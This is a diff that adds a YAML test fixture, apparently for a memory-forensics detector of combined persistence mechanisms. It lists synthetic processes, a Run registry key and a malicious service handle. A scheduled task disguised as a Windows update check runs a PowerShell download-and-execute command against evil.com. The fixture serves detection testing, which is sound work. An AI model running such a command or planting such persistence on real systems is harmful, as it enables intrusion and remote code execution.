@@ -1,0 +1,14 @@
+description: multiple persistence mechanisms on same system
+artifacts:
+  process:
+    - {pid: 1000, ppid: 4, name: explorer.exe, create_time: "2026-01-01T12:00:00Z", eprocess_addr: 10000}
+    - {pid: 2000, ppid: 4, name: svchost.exe, create_time: "2026-01-01T12:00:00Z", eprocess_addr: 20000}
+    - {pid: 3000, ppid: 4, name: services.exe, create_time: "2026-01-01T12:00:00Z", eprocess_addr: 30000}
+  registry_key:
+    - {owner_pid: 1000, key_path: "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run", value_name: "Malware", value_data: "C:\\Users\\user\\AppData\\Local\\Temp\\evil.exe", key_type: "Run"}
+  scheduled_task:
+    - {owner_pid: 2000, task_name: "WindowsUpdateCheck", task_path: "\\Microsoft\\Windows\\WindowsUpdate", command: "powershell.exe -c IEX (New-Object Net.WebClient).DownloadString('http://evil.com/payload')", author: "SYSTEM", enabled: true}
+  handle:
+    - {owner_pid: 3000, handle_type: "Service", target_name: "C:\\Users\\user\\AppData\\Local\\Temp\\malicious_service.exe", target_pid: 3000, granted_access: 983551}
+expect:
+  findings: [memory.persistence_combined]
